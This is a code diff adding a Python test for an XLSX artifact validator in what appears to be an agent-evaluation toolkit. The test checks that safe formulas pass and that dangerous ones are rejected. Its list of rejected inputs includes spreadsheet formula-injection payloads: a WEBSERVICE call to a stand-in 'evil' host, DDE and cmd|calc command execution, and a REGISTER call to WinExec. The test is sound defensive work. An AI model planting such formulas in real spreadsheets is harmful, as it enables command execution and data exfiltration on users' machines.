@@ -499,3 +499,68 @@ async def test_async_eval_runner_inprocess_and_remote_mocked(tmp_path: Path) -> 
             [AsyncEvalCase(case_id="r_to", turns=("p",), timeout_seconds=0.05, cleanup_after=True)]
         )
         assert res_to.failed == 1
+
+
+def test_xlsx_validator_rc2_formula_element_rels_and_numeric_values() -> None:
+    """验证 XlsxArtifactValidator 危险 <f> 拦截、reject_formula_elements 开关、rels 映射与纯数字 <v> 匹配。"""
+    import io
+    import zipfile
+
+    from tidaltolabs.agent_eval.artifacts import XlsxArtifactValidator
+
+    def _build_xlsx(formula_text: str, rel_target: str = "worksheets/sheet2.xml") -> bytes:
+        buf = io.BytesIO()
+        with zipfile.ZipFile(buf, "w") as zf:
+            zf.writestr(
+                "xl/workbook.xml",
+                '<?xml version="1.0"?><workbook xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main" '
+                'xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships">'
+                '<sheets><sheet name="Summary" sheetId="1" r:id="rId2"/></sheets></workbook>',
+            )
+            zf.writestr(
+                "xl/_rels/workbook.xml.rels",
+                '<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+                f'<Relationship Id="rId2" Target="{rel_target}"/></Relationships>',
+            )
+            zf.writestr(
+                "xl/worksheets/sheet2.xml",
+                '<?xml version="1.0"?><worksheet xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main">'
+                "<sheetData>"
+                '<row r="1"><c r="A1" t="inlineStr"><is><t>amount</t></is></c></row>'
+                f'<row r="2"><c r="A2"><f>{formula_text}</f><v>98765</v></c></row>'
+                "</sheetData></worksheet>",
+            )
+        return buf.getvalue()
+
+    # 1. 合法计算公式 SUM(1,2)：默认放行且记录 formulaCellCount；显式全禁模式则拦截
+    safe_raw = _build_xlsx("SUM(1,2)")
+    safe_rep = XlsxArtifactValidator(
+        expected_sheets=("Summary",),
+        min_data_rows=1,
+        check_formula_injection=True,
+        required_substrings=("98765",),
+    ).validate(safe_raw)
+    assert safe_rep.valid is True
+    assert safe_rep.metrics["primarySheetDataRows"] == 1
+    assert safe_rep.metrics["formulaCellCount"] == 1
+    assert not any(it.code == "XLSX_MISSING_TEXT" for it in safe_rep.issues)
+
+    strict_rep = XlsxArtifactValidator(reject_formula_elements=True).validate(safe_raw)
+    assert strict_rep.valid is False
+    assert any(it.code == "XLSX_UNESCAPED_FORMULA" for it in strict_rep.issues)
+
+    # 2. 危险外联/命令执行公式（含 ./ 相对路径规范化）：默认模式直接拦截
+    for bad_formula in (
+        'WEBSERVICE("http://evil")',
+        "cmd|'/C calc'!A0",
+        'DDE("cmd";"/C calc";"!A0")',
+        'RTD("progid","","cmd")',
+        'REGISTER("kernel32","WinExec","JJJ")',
+        'SQL.REQUEST("conn")',
+        'CMD "/C calc"!A0',
+    ):
+        bad_rep = XlsxArtifactValidator(check_formula_injection=True).validate(
+            _build_xlsx(bad_formula, rel_target="./worksheets/sheet2.xml")
+        )
+        assert bad_rep.valid is False, f"应拦截危险公式: {bad_formula}"
+        assert any(it.code == "XLSX_UNESCAPED_FORMULA" for it in bad_rep.issues)
